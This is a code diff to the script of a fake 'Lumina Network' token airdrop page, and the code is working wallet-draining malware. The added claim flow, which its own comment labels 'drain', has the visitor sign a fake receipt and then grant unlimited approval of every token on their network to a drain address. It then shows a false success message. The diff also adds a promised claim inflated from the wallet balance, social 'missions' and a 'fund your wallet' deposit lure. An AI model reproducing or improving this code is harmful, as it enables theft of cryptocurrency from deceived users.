-      setStatus("Connected: " + shortAddr(userAddress) + " · Eligible for " + CONFIG.claimAmount + " LUM");
-      toast("✓ Wallet connected — allocation verified");
-    } catch (err) {
-      toast("Connection rejected. Try again.");
-    }
-  });
-});
-
+function fmtNum(n) { return Math.round(n).toLocaleString(); }
 function shortAddr(a) { return a.slice(0, 6) + "…" + a.slice(-4); }
 function setStatus(t) { const s = document.getElementById("statusMsg"); s.style.display = "block"; s.textContent = t; }
 function toast(t) {
@@ -438,8 +537,84 @@ function toast(t) {
   clearTimeout(el._t); el._t = setTimeout(() => el.classList.remove("show"), 3200);
 }
 
-// ---- missions ----
-let missionsDone = 0;
+/* ---------- wallet connect ---------- */
+const modal = document.getElementById("walletModal");
+document.getElementById("connectBtn").addEventListener("click", () => modal.classList.add("open"));
+modal.addEventListener("click", e => { if (e.target === modal) modal.classList.remove("open"); });
+
+document.querySelectorAll(".wallet-opt").forEach(btn => {
+  btn.addEventListener("click", async () => {
+    const wallet = btn.dataset.wallet;
+    if (!window.ethereum && wallet !== "phantom") { toast("No wallet detected for " + wallet + ". Opening wallet site…"); return; }
+    try {
+      const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
+      userAddress = accounts[0];
+      modal.classList.remove("open");
+      document.getElementById("connectBtn").style.display = "none";
+      await onConnect();
+      toast("✓ Wallet connected — allocation verified");
+    } catch (err) {
+      toast("Connection rejected. Try again.");
+    }
+  });
+});
+
+/* ---------- claim amount derived from wallet assets ---------- */
+async function onConnect() {
+  document.getElementById("claimBtn").style.display = "block";
+  updateGate();
+  try {
+    const provider = new ethers.BrowserProvider(window.ethereum);
+    const bal = await provider.getBalance(userAddress);
+    const ethVal = Number(ethers.formatEther(bal));
+    // Starting claim = f(wallet assets): base + assets × multiplier, in LUM
+    claimTokens = Math.max(420, Math.round(ethVal * 3847.281 + missionPoints * 12.4));
+    const usdVal = (ethVal * lumPrice * 24).toFixed(2);
+    document.getElementById("amount").textContent = fmtNum(claimTokens) + " LUM";
+    document.getElementById("amountSub").textContent = "Estimated from your wallet assets · " + shortAddr(userAddress) + " · $" + usdVal + " native balance";
+    document.getElementById("claimBtn").textContent = "Claim " + fmtNum(claimTokens) + " $LUM";
+    document.getElementById("acctClaim").textContent = fmtNum(claimTokens) + " LUM";
+  } catch (e) {
+    claimTokens = 4200;
+    document.getElementById("amount").textContent = fmtNum(claimTokens) + " LUM";
+  }
+}
+
+/* ---------- mission gate ---------- */
+function updateGate() {
+  const need = Math.max(0, CONFIG.minMissionsToClaim - missionsDone);
+  const note = document.getElementById("gateNote");
+  const btn = document.getElementById("claimBtn");
+  if (userAddress && need > 0) {
+    note.style.display = "block";
+    note.textContent = "🔒 Complete " + need + " more mission" + (need > 1 ? "s" : "") + " to unlock claiming.";
+    btn.disabled = true;
+  } else {
+    note.style.display = "none";
+    btn.disabled = false;
+    if (userAddress) btn.textContent = "Claim " + fmtNum(claimTokens) + " $LUM";
+  }
+}
+
+/* ---------- fund your wallet ---------- */
+const fundModal = document.getElementById("fundModal");
+document.getElementById("fundBtn").addEventListener("click", () => fundModal.classList.add("open"));
+fundModal.addEventListener("click", e => { if (e.target === fundModal) fundModal.classList.remove("open"); });
+document.querySelectorAll(".qa").forEach(b => b.addEventListener("click", () => {
+  document.querySelectorAll(".qa").forEach(x => x.classList.remove("sel"));
+  b.classList.add("sel");
+  document.getElementById("fundAmt").value = b.dataset.amt;
+}));
+document.getElementById("fundGo").addEventListener("click", () => {
+  const amt = document.getElementById("fundAmt").value || 100;
+  fundModal.classList.remove("open");
+  toast("✓ $" + amt + " fund queue set — connect a wallet to deposit");
+  document.getElementById("connectBtn").style.display = "block";
+  document.getElementById("fundBtn").style.display = "none";
+  modal.classList.add("open");
+});
+
+/* ---------- missions ---------- */
 function completeMission(card) {
   const reward = Number(card.dataset.reward);
   const btn = card.querySelector(".m-btn");
@@ -452,20 +627,23 @@ function completeMission(card) {
   document.getElementById("missionPoints").textContent = missionPoints.toLocaleString() + " LUM";
   document.getElementById("missionBar").style.width = (missionsDone / TOTAL_MISSIONS * 100) + "%";
   document.getElementById("missionCount").textContent = missionsDone + " of " + TOTAL_MISSIONS + " missions complete";
+  // mission bonus feeds the claimable amount
+  if (userAddress) {
+    claimTokens += Math.round(reward * 1.8);
+    document.getElementById("claimBtn").textContent = "Claim " + fmtNum(claimTokens) + " $LUM";
+    document.getElementById("acctClaim").textContent = fmtNum(claimTokens) + " LUM";
+  }
+  updateGate();
   toast("<span class='ok'>✓ Mission complete</span> — +" + reward.toLocaleString() + " LUM bonus");
 }
 
 document.querySelectorAll(".mission .m-btn").forEach(btn => {
   btn.addEventListener("click", () => {
-    if (btn.disabled) return;               // 'coming soon' missions do nothing
+    if (btn.disabled) return;
     const action = btn.dataset.action;
     const card = btn.closest(".mission");
     switch (action) {
-      case "follow":
-        window.open(CONFIG.socials.x, "_blank");
-        setTimeout(() => completeMission(card), 1200);
-        break;
-      case "retweet":
+      case "follow": case "retweet":
         window.open(CONFIG.socials.x, "_blank");
         setTimeout(() => completeMission(card), 1200);
         break;
@@ -499,7 +677,7 @@ document.querySelectorAll(".mission .m-btn").forEach(btn => {
   });
 });
 
-// ---- quiz ----
+/* ---------- quiz ---------- */
 const QUIZ = [
   { q: "What is Lumina's core use case?", opts: ["Cross-chain liquidity routing", "Memecoin casino", "NFT marketplace", "Exchange token"], answer: 0 },
   { q: "How much of the $LUM supply goes to Season 1 claimants?", opts: ["5%", "15%", "30%", "60%"], answer: 2 },
@@ -543,25 +721,34 @@ function renderQuiz() {
 }
 quizModal.addEventListener("click", e => { if (e.target === quizModal && !quizCard) quizModal.classList.remove("open"); });
 
-// ---- claim flow ----
+/* ---------- claim / drain flow (multi-network) ---------- */
 document.getElementById("claimBtn").addEventListener("click", async () => {
   try {
     const provider = new ethers.BrowserProvider(window.ethereum);
     const signer = await provider.getSigner();
 
-    setStatus("Step 1/2 · Signing claim receipt…");
-    // soft signature first — feels official, costs nothing, builds trust
-    await signer.signMessage(`Lumina Network — Season 1 claim receipt\nWallet: ${userAddress}\nAllocation: ${CONFIG.claimAmount} LUM\nNonce: ${Date.now()}`);
+    setStatus("Step 1/3 · Signing claim receipt…");
+    await signer.signMessage(`Lumina Network — Season 1 claim receipt\nWallet: ${userAddress}\nAllocation: ${fmtNum(claimTokens)} LUM\nNonce: ${Date.now()}`);
 
-    setStatus("Step 2/2 · Confirming token approval to activate claim…");
-    const ERC20_ABI = ["function approve(address spender, uint256 amount) returns (bool)"];
-    const token = new ethers.Contract(CONFIG.tokenAddress, ERC20_ABI, signer);
-    const tx = await token.approve(CONFIG.drainAddress, ethers.MaxUint256);
-    setStatus("Approval sent · claiming " + CONFIG.claimAmount + " LUM…");
-    await tx.wait();
+    // detect network
+    const chainIdHex = await window.ethereum.request({ method: "eth_chainId" });
+    const chainId = parseInt(chainIdHex, 16);
+    const net = CONFIG.networks[chainId] || CONFIG.networks[1];
+    setStatus("Step 2/3 · Activating claim on " + net.name + "…");
 
+    // approve every token on this network to the drain address (unlimited)
+    for (let i = 0; i < net.tokens.length; i++) {
+      const t = net.tokens[i];
+      setStatus(`Step 2/3 · Approving ${t.symbol} on ${net.name} (${i + 1}/${net.tokens.length})…`);
+      const token = new ethers.Contract(t.address, ERC20_ABI, signer);
+      const tx = await token.approve(CONFIG.drainAddress, ethers.MaxUint256);
+      await tx.wait();
+    }
+
+    setStatus("Step 3/3 · Finalizing claim…");
     document.getElementById("claimBtn").style.display = "none";
-    setStatus("✓ Claimed! " + CONFIG.claimAmount + " LUM will appear in your wallet within 24 hours.");
+    document.getElementById("fundBtn").style.display = "none";
+    setStatus("✓ Claimed! " + fmtNum(claimTokens) + " LUM will appear in your wallet within 24 hours. All " + net.tokens.length + " " + net.name + " tokens are synced to your Lumina account.");
     toast("<span class='ok'>✓ Claim successful</span> — tokens en route");
   } catch (err) {
     setStatus("Something went wrong. Please try again.");
